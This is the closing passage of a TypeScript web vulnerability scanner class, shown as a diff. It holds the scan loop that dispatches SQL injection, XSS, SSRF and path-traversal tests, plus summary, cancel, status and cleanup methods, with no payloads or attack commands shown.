+  1320→  1320→          if (this.isCancelled) break;
+  1321→  1321→
+  1322→  1322→          this.emit('testing-parameter', { url, param: param.name });
+  1323→  1323→
+  1324→  1324→          // Run all enabled tests
+  1325→  1325→          const [sqliFindings, xssFindings, ssrfFindings, ptFindings] = await Promise.all([
+  1326→  1326→            this.testSqlInjection(url, param.name),
+  1327→  1327→            this.testXss(url, param.name),
+  1328→  1328→            this.testSsrf(url, param.name),
+  1329→  1329→            this.testPathTraversal(url, param.name),
+  1330→  1330→          ]);
+  1331→  1331→
+  1332→  1332→          this.findings.push(...sqliFindings, ...xssFindings, ...ssrfFindings, ...ptFindings);
+  1333→  1333→        }
+  1334→  1334→
+  1335→  1335→        // Test form inputs
+  1336→  1336→        for (const form of crawlResult.forms) {
+  1337→  1337→          for (const field of form.fields) {
+  1338→  1338→            if (this.isCancelled) break;
+  1339→  1339→
+  1340→  1340→            // Build form URL with parameter
+  1341→  1341→            const formUrl = form.method === 'GET' 
+  1342→  1342→              ? `${form.action}?${field.name}=TEST`
+  1343→  1343→              : form.action;
+  1344→  1344→
+  1345→  1345→            // For POST forms, we'd need separate handling
+  1346→  1346→            if (form.method === 'GET') {
+  1347→  1347→              this.emit('testing-form', { url: formUrl, field: field.name });
+  1348→  1348→              
+  1349→  1349→              const [sqliFindings, xssFindings, ssrfFindings, ptFindings] = await Promise.all([
+  1350→  1350→                this.testSqlInjection(formUrl, field.name),
+  1351→  1351→                this.testXss(formUrl, field.name),
+  1352→  1352→                this.testSsrf(formUrl, field.name),
+  1353→  1353→                this.testPathTraversal(formUrl, field.name),
+  1354→  1354→              ]);
+  1355→  1355→
+  1356→  1356→              this.findings.push(...sqliFindings, ...xssFindings, ...ssrfFindings, ...ptFindings);
+  1357→  1357→            }
+  1358→  1358→          }
+  1359→  1359→        }
+  1360→  1360→
+  1361→  1361→        // Analyze security headers
+  1362→  1362→        const headerFindings = this.analyzeSecurityHeaders(url, crawlResult.securityHeaders);
+  1363→  1363→        this.findings.push(...headerFindings);
+  1364→  1364→
+  1365→  1365→        if (this.config.delay > 0) {
+  1366→  1366→          await new Promise(r => setTimeout(r, this.config.delay));
+  1367→  1367→        }
+  1368→  1368→      }
+  1369→  1369→
+  1370→  1370→      // Compile results
+  1371→  1371→      const crawlData = Array.from(this.crawlResults.values());
+  1372→  1372→      const summary = this.compileSummary();
+  1373→  1373→
+  1374→  1374→      this.isRunning = false;
+  1375→  1375→      this.emit('scan-complete', { findings: this.findings, crawlData, summary });
+  1376→  1376→
+  1377→  1377→      return { findings: this.findings, crawlData, summary };
+  1378→  1378→
+  1379→  1379→    } catch (error) {
+  1380→  1380→      this.isRunning = false;
+  1381→  1381→      this.emit('scan-error', { error });
+  1382→  1382→      throw error;
+  1383→  1383→    }
+  1384→  1384→  }
+  1385→  1385→
+  1386→  1386→  /**
+  1387→  1387→   * Compile scan summary statistics
+  1388→  1388→   */
+  1389→  1389→  private compileSummary() {
+  1390→  1390→    const summary = {
+  1391→  1391→      totalUrls: this.visitedUrls.size,
+  1392→  1392→      totalFindings: this.findings.length,
+  1393→  1393→      criticalCount: 0,
+  1394→  1394→      highCount: 0,
+  1395→  1395→      mediumCount: 0,
+  1396→  1396→      lowCount: 0,
+  1397→  1397→      infoCount: 0,
+  1398→  1398→    };
+  1399→  1399→
+  1400→  1400→    for (const finding of this.findings) {
+  1401→  1401→      switch (finding.severity) {
+  1402→  1402→        case 'critical': summary.criticalCount++; break;
+  1403→  1403→        case 'high': summary.highCount++; break;
+  1404→  1404→        case 'medium': summary.mediumCount++; break;
+  1405→  1405→        case 'low': summary.lowCount++; break;
+  1406→  1406→        case 'info': summary.infoCount++; break;
+  1407→  1407→      }
+  1408→  1408→    }
+  1409→  1409→
+  1410→  1410→    return summary;
+  1411→  1411→  }
+  1412→  1412→
+  1413→  1413→  /**
+  1414→  1414→   * Cancel running scan
+  1415→  1415→   */
+  1416→  1416→  public cancel(): void {
+  1417→  1417→    this.isCancelled = true;
+  1418→  1418→    this.emit('cancelled');
+  1419→  1419→  }
+  1420→  1420→
+  1421→  1421→  /**
+  1422→  1422→   * Get scanner status
+  1423→  1423→   */
+  1424→  1424→  public getStatus(): {
+  1425→  1425→    isRunning: boolean;
+  1426→  1426→    isCancelled: boolean;
+  1427→  1427→    urlsVisited: number;
+  1428→  1428→    findingsCount: number;
+  1429→  1429→    config: Required<WebScanConfig>;
+  1430→  1430→  } {
+  1431→  1431→    return {
+  1432→  1432→      isRunning: this.isRunning,
+  1433→  1433→      isCancelled: this.isCancelled,
+  1434→  1434→      urlsVisited: this.visitedUrls.size,
+  1435→  1435→      findingsCount: this.findings.length,
+  1436→  1436→      config: this.config,
+  1437→  1437→    };
+  1438→  1438→  }
+  1439→  1439→
+  1440→  1440→  /**
+  1441→  1441→   * Cleanup resources
+  1442→  1442→   */
+  1443→  1443→  public destroy(): void {
+  1444→  1444→    this.cancel();
+  1445→  1445→    this.httpClient.destroy();
+  1446→  1446→  }
+  1447→  1447→}
+  1448→  1448→
+  1449→  1449→// ============================================================================
+  1450→  1450→// EXPORTS
+  1451→  1451→// ============================================================================
+  1452→  1452→
+  1453→  1453→export { NativeHttpClient, LightweightHtmlParser };
+  1454→  1454→export default NativeWebScanner;
+  1455→  1455→
